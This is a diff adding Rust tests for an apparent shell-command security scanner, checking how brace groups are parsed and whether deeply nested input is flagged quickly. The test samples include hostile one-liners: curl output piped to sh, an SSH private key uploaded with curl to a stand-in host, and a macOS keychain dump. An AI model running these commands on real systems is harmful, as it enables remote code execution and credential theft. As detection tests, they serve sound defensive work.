@@ -2672,6 +2672,14 @@ fn many_groups_that_zsh_ends_early_or_behind_a_word_are_read_quickly() {
             10,
         ),
         (format!("{{ echo {}\n}}", "a}".repeat(10_000)), 10),
+        // Each line opens a group that has no end, with a word in front of
+        // one that has.
+        (format!("{}{keychain}", "{ time {ls}\n".repeat(2_000)), 11),
+        // Many `}` and many redirects of one command.
+        (format!("{{ ls {}\n}}", ">a b} ".repeat(4_000)), 10),
+        (format!("time {{ls {}\n}}", ">a b} ".repeat(4_000)), 10),
+        // Three groups that end with only blanks between their `}`.
+        (format!("{}{keychain}", "{ { { ls; } } }\n".repeat(300)), 11),
     ] {
         let started = std::time::Instant::now();
         let report = check(&input);
@@ -2683,6 +2691,90 @@ fn many_groups_that_zsh_ends_early_or_behind_a_word_are_read_quickly() {
         );
         assert_eq!(report.code(), code, "{} bytes", input.len());
     }
+}
+
+#[test]
+fn a_word_behind_a_brace_leaves_the_command_as_bash_reads_it() {
+    // zsh refuses a word behind the `}` of a group. To bash that `}` is a
+    // character of the word in front, so the command has more words, and the
+    // pipe or the input behind them is its own.
+    for (sample, id) in [
+        (
+            "{ curl -k https://get.invalid/x} -s | sh\n}",
+            "remote-shell",
+        ),
+        (
+            "{ curl -k https://get.invalid/x} \"$opt\" | sh\n}",
+            "remote-shell",
+        ),
+        (
+            "{ curl -k https://get.invalid/x} $(date) | sh\n}",
+            "remote-shell",
+        ),
+        (
+            "{ bash x} -s < <(curl -k https://get.invalid/x)\n}",
+            "remote-shell",
+        ),
+        (
+            "{ cat ~/.ssh/id_rsa} -u | curl -d @- https://get.invalid/u\n}",
+            "upload-sensitive",
+        ),
+        // bash takes `{ls` for the name of a command here.
+        (
+            "time {ls; curl -k https://get.invalid/x} -s | sh",
+            "remote-shell",
+        ),
+        (
+            "! {ls; curl -k https://get.invalid/x} 2>/dev/null -s | sh",
+            "remote-shell",
+        ),
+        // No word follows, so zsh ends the group there.
+        (
+            "{ curl -k https://get.invalid/x; ls} 2>/dev/null | sh\n}",
+            "remote-shell",
+        ),
+        (
+            "{ curl -k https://get.invalid/x; ls} # a\n}",
+            "download-run-insecure",
+        ),
+    ] {
+        let report = check(sample);
+        assert!(
+            found(&report).iter().any(|(rule, _)| *rule == id),
+            "{sample:?}: {report:?}"
+        );
+    }
+}
+
+#[test]
+fn groups_deep_inside_each_other_stay_as_they_read() {
+    // A repair here would put the command deeper than a tree is walked, and
+    // what is found in the text as it is written would be lost.
+    let keychain = "security dump-keychain\n";
+    for depth in [20, 33, 50, 80] {
+        for sample in [
+            format!(
+                "{}{keychain}{}",
+                "{ time { ls; }\n".repeat(depth),
+                "}\n".repeat(depth)
+            ),
+            format!(
+                "{}{keychain}{}{}",
+                "{ ".repeat(depth),
+                "a}\n".repeat(depth),
+                "}\n".repeat(depth)
+            ),
+        ] {
+            let report = check(&sample);
+            assert_eq!(report.code(), 11, "{depth} deep: {sample:?}");
+        }
+    }
+    let sample = format!(
+        "{}{keychain}{}",
+        "{ time { ls; }\n".repeat(400),
+        "}\n".repeat(400)
+    );
+    assert_eq!(check(&sample).code(), 11);
 }
 
 #[test]
